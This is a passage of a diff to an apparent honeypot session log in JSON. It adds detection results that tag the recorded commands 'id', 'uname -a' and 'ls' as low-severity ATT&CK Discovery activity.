+      "tactic": "Discovery",
+      "technique": "T1033"
+     },
+     {
+      "commands": [
+       2
+      ],
+      "description": "Reads kernel, CPU, memory, disk or OS details.",
+      "label": "Discovery",
+      "name": "System Information Discovery",
+      "rule_id": "DET-DIS-001",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1082"
+     },
+     {
+      "commands": [
+       3
+      ],
+      "description": "Lists or searches files and directories.",
+      "label": "Discovery",
+      "name": "File and Directory Discovery",
+      "rule_id": "DET-DIS-006",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1083"
+     }
+    ],
+    "highest_severity": "low",
+    "labels": [
+     "Discovery"
+    ],
+    "unexplained_commands": [],
+    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+   },
    "download_count": 0,
    "ended_at": "2026-12-01T10:34:17.000000Z",
    "event_count": 6,
    "full_session": "id uname -a ls",
    "full_session_rule": "section0-v1",
    "has_downloads": 0,
+   "intent": [
+    {
+     "label": "Discovery",
+     "model_method": null,
+     "source": "rules_only"
+    }
+   ],
    "last_activity_at": "2026-12-01T10:34:17.000000Z",
    "predictions": [],
    "report": null,
@@ -8324,12 +9407,42 @@
      "target_profile": "PROFILE_D"
     }
    ],
+   "detections": {
+    "commands_scanned": 1,
+    "detections": [
+     {
+      "commands": [
+       1
+      ],
+      "description": "Asks who is logged in or which user it runs as.",
+      "label": "Discovery",
+      "name": "System Owner/User Discovery",
+      "rule_id": "DET-DIS-002",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1033"
+     }
+    ],
+    "highest_severity": "low",
+    "labels": [
+     "Discovery"
+    ],
+    "unexplained_commands": [],
+    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+   },
    "download_count": 0,
    "ended_at": "2026-12-01T10:35:18.000000Z",
    "event_count": 4,
    "full_session": "id",
    "full_session_rule": "section0-v1",
    "has_downloads": 0,
+   "intent": [
+    {
+     "label": "Discovery",
+     "model_method": null,
+     "source": "rules_only"
+    }
+   ],
    "last_activity_at": "2026-12-01T10:35:18.000000Z",
    "predictions": [],
    "report": null,
@@ -8430,12 +9543,54 @@
      "target_profile": "PROFILE_D"
     }
    ],
+   "detections": {
+    "commands_scanned": 2,
+    "detections": [
+     {
+      "commands": [
+       1
+      ],
+      "description": "Asks who is logged in or which user it runs as.",
+      "label": "Discovery",
+      "name": "System Owner/User Discovery",
+      "rule_id": "DET-DIS-002",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1033"
+     },
+     {
+      "commands": [
+       2
+      ],
+      "description": "Reads kernel, CPU, memory, disk or OS details.",
+      "label": "Discovery",
+      "name": "System Information Discovery",
+      "rule_id": "DET-DIS-001",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1082"
+     }
+    ],
+    "highest_severity": "low",
+    "labels": [
+     "Discovery"
+    ],
+    "unexplained_commands": [],
+    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+   },
    "download_count": 0,
    "ended_at": "2026-12-01T10:36:19.000000Z",
    "event_count": 5,
    "full_session": "id uname -a",
    "full_session_rule": "section0-v1",
    "has_downloads": 0,
+   "intent": [
+    {
+     "label": "Discovery",
+     "model_method": null,
+     "source": "rules_only"
+    }
+   ],
    "last_activity_at": "2026-12-01T10:36:19.000000Z",
    "predictions": [],
    "report": null,
@@ -8537,12 +9692,66 @@
      "target_profile": "PROFILE_B"
     }
    ],
+   "detections": {
+    "commands_scanned": 3,
+    "detections": [
+     {
+      "commands": [
+       1
+      ],
+      "description": "Asks who is logged in or which user it runs as.",
+      "label": "Discovery",
+      "name": "System Owner/User Discovery",
+      "rule_id": "DET-DIS-002",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1033"
+     },
+     {
+      "commands": [
+       2
+      ],
+      "description": "Reads kernel, CPU, memory, disk or OS details.",
+      "label": "Discovery",
+      "name": "System Information Discovery",
+      "rule_id": "DET-DIS-001",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1082"
+     },
+     {
+      "commands": [
+       3
+      ],
+      "description": "Lists or searches files and directories.",
+      "label": "Discovery",
+      "name": "File and Directory Discovery",
+      "rule_id": "DET-DIS-006",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1083"
+     }
+    ],
+    "highest_severity": "low",
+    "labels": [
+     "Discovery"
+    ],
+    "unexplained_commands": [],
+    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+   },
    "download_count": 0,
    "ended_at": "2026-12-01T10:37:20.000000Z",
    "event_count": 6,
    "full_session": "id uname -a ls",
    "full_session_rule": "section0-v1",
    "has_downloads": 0,
+   "intent": [
+    {
+     "label": "Discovery",
+     "model_method": null,
+     "source": "rules_only"
+    }
+   ],
    "last_activity_at": "2026-12-01T10:37:20.000000Z",
    "predictions": [],
    "report": null,
@@ -8642,12 +9851,42 @@
      "target_profile": "PROFILE_G"
     }
    ],
+   "detections": {
+    "commands_scanned": 1,
+    "detections": [
+     {
+      "commands": [
+       1
+      ],
+      "description": "Asks who is logged in or which user it runs as.",
+      "label": "Discovery",
+      "name": "System Owner/User Discovery",
+      "rule_id": "DET-DIS-002",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1033"
+     }
+    ],
+    "highest_severity": "low",
+    "labels": [
+     "Discovery"
+    ],
+    "unexplained_commands": [],
+    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+   },
    "download_count": 0,
    "ended_at": "2026-12-01T10:38:21.000000Z",
    "event_count": 4,
    "full_session": "id",
    "full_session_rule": "section0-v1",
    "has_downloads": 0,
+   "intent": [
+    {
+     "label": "Discovery",
+     "model_method": null,
+     "source": "rules_only"
+    }
+   ],
    "last_activity_at": "2026-12-01T10:38:21.000000Z",
    "predictions": [],
    "report": null,
@@ -8748,12 +9987,54 @@
      "target_profile": "PROFILE_D"
     }
    ],
+   "detections": {
+    "commands_scanned": 2,
+    "detections": [
+     {
+      "commands": [
+       1
+      ],
+      "description": "Asks who is logged in or which user it runs as.",
+      "label": "Discovery",
+      "name": "System Owner/User Discovery",
+      "rule_id": "DET-DIS-002",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1033"
+     },
+     {
+      "commands": [
+       2
+      ],
+      "description": "Reads kernel, CPU, memory, disk or OS details.",
+      "label": "Discovery",
+      "name": "System Information Discovery",
+      "rule_id": "DET-DIS-001",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1082"
+     }
+    ],
+    "highest_severity": "low",
+    "labels": [
+     "Discovery"
+    ],
+    "unexplained_commands": [],
+    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+   },
    "download_count": 0,
    "ended_at": "2026-12-01T10:39:22.000000Z",
    "event_count": 5,
    "full_session": "id uname -a",
    "full_session_rule": "section0-v1",
    "has_downloads": 0,
+   "intent": [
+    {
+     "label": "Discovery",
+     "model_method": null,
+     "source": "rules_only"
+    }
+   ],
    "last_activity_at": "2026-12-01T10:39:22.000000Z",
    "predictions": [],
    "report": null,
@@ -8855,12 +10136,66 @@
      "target_profile": "PROFILE_G"
     }
    ],
+   "detections": {
+    "commands_scanned": 3,
+    "detections": [
+     {
+      "commands": [
+       1
+      ],
+      "description": "Asks who is logged in or which user it runs as.",
+      "label": "Discovery",
+      "name": "System Owner/User Discovery",
+      "rule_id": "DET-DIS-002",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1033"
+     },
+     {
+      "commands": [
+       2
+      ],
+      "description": "Reads kernel, CPU, memory, disk or OS details.",
+      "label": "Discovery",
+      "name": "System Information Discovery",
+      "rule_id": "DET-DIS-001",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1082"
+     },
+     {
+      "commands": [
+       3
+      ],
+      "description": "Lists or searches files and directories.",
+      "label": "Discovery",
+      "name": "File and Directory Discovery",
+      "rule_id": "DET-DIS-006",
+      "severity": "low",
+      "tactic": "Discovery",
+      "technique": "T1083"
+     }
+    ],
+    "highest_severity": "low",
+    "labels": [
+     "Discovery"
+    ],
+    "unexplained_commands": [],
+    "version": "cdp-detect-v1@sha256:eb4045f9e8d65112"
+   },
    "download_count": 0,
    "ended_at": "2026-12-01T10:40:23.000000Z",
    "event_count": 6,
    "full_session": "id uname -a ls",
    "full_session_rule": "section0-v1",
    "has_downloads": 0,
+   "intent": [
+    {
+     "label": "Discovery",
+     "model_method": null,
+     "source": "rules_only"
+    }
+   ],
    "last_activity_at": "2026-12-01T10:40:23.000000Z",
    "predictions": [],
    "report": null,
